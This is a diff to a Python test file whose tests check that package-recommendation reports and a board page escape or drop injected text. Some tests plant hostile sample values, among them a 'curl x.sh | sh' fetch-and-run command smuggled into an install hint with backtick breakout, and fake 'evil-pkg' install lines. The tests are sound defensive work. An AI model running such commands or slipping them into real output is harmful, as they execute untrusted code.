@@ -13,7 +13,7 @@ from puzzle import pipeline
 from puzzle.board import board_data, board_html
 from puzzle.ledger import build_ledger, notices_markdown
 from puzzle.models import DecisionResult, Mode, PieceSet, ReadResult, Repo, RunMeta, ScoreResult, SearchResult
-from puzzle.report import assembly_markdown, load_repos, report_markdown, topo_order
+from puzzle.report import assembly_markdown, code, load_repos, report_markdown, topo_order
 from puzzle.runstore import RunStore
 
 SAMPLE = Path(__file__).parent / "fixtures" / "sample_run"
@@ -206,13 +206,29 @@ def test_stage_report_cli_level(ctx, tmp_path):
     assert "★ 16k" in (run_dir / "REPORT.md").read_text()
 
 
-def test_install_hint_rendered_as_escaped_code_span(ctx, sample):
+def test_stored_command_and_prose_cannot_smuggle_a_package_in(ctx, sample):
     s = sample
-    d = next(d for d in s["decisions"].decisions if d.mode == Mode.DEPEND)
+    d = next(d for d in s["decisions"].decisions if d.piece_id == "tempo")
     d.install_hint = "uv add `foo`; curl x.sh | sh; `"  # as if a bad name got past decide
+    d.reason, d.risks = "Best fit. Install: npm i evil-pkg.", ["`pip install evil-pkg` is slow"]
     ledger = build_ledger(ctx, s["pieces"], s["decisions"], s["reads"], "Music Mapper")
+    assert next(e for e in ledger.entries if e.piece_id == "tempo").package == "pypi:librosa"
     for text in (assembly_markdown(s["pieces"], s["decisions"], s["reads"], ledger),
-                 report_markdown(s["pieces"], s["search"], s["scores"], s["reads"], s["decisions"], ledger,
-                                 s["meta"])):
-        line = next(ln for ln in text.splitlines() if "curl x.sh" in ln)
-        assert "`foo`" not in line and line.count("`") == 2  # one code span, no breakout
+                 report_markdown(s["pieces"], s["search"], s["scores"], s["reads"], s["decisions"], ledger, s["meta"]),
+                 board_html(s["pieces"], s["search"], s["scores"], s["reads"], s["decisions"], s["meta"])):
+        assert "curl x.sh" not in text and "evil-pkg" not in text and "uv add librosa" in text
+
+
+def test_code_span_cannot_be_broken_out_of():
+    span = code("uv add `foo`; curl x.sh | sh; `")
+    assert "`foo`" not in span and span.count("`") == 2
+
+
+def test_unread_reads_print_no_package(ctx, sample):
+    s = sample
+    for r in s["reads"].reports:
+        r.identities = None  # a run saved before package identity checks
+    ledger = build_ledger(ctx, s["pieces"], s["decisions"], s["reads"], "Music Mapper")
+    assert not any(e.package for e in ledger.entries)
+    text = assembly_markdown(s["pieces"], s["decisions"], s["reads"], ledger)
+    assert "uv add" not in text and "was not checked" in text
